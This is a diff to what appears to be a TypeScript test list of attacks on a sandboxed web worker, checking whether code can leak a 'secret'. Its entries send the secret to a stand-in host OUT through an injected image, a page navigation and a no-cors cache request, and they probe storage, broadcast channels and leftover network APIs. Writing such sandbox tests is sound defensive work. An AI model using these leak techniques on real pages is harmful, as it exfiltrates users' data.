@@ -36,7 +36,7 @@ export const ATTACKS: readonly Attack[] = [
   inWorker('the page', "document.body.innerHTML = '<img src=OUT/img?secret>'"),
   inWorker('another address', "location.href = 'OUT/go?secret'"),
   inWorker('what is kept in the browser', "const d = indexedDB.open('x'); await new Promise((a, b) => { d.onsuccess = a; d.onerror = b; })"),
-  inWorker('what is kept for the network', "await caches.open('x')"),
+  inWorker('what is kept for the network', "const c = await caches.open('x'); await c.add(new Request('OUT/cache?secret', { mode: 'no-cors' }))"),
   inWorker('other windows', "new BroadcastChannel('x').postMessage('secret')", true),
   inWorker('what was taken away, from its prototype', "let on = (0, eval)('this'); const found = []; while (on) { for (const n of ['fetch', 'XMLHttpRequest', 'WebSocket', 'importScripts', 'Worker', 'indexedDB', 'postMessage']) if (Object.getOwnPropertyDescriptor(on, n)?.value ?? Object.getOwnPropertyDescriptor(on, n)?.get) found.push(n); on = Object.getPrototypeOf(on); } if (found.length === 0) throw new Error('nothing left'); return found.join()", true),
 ];
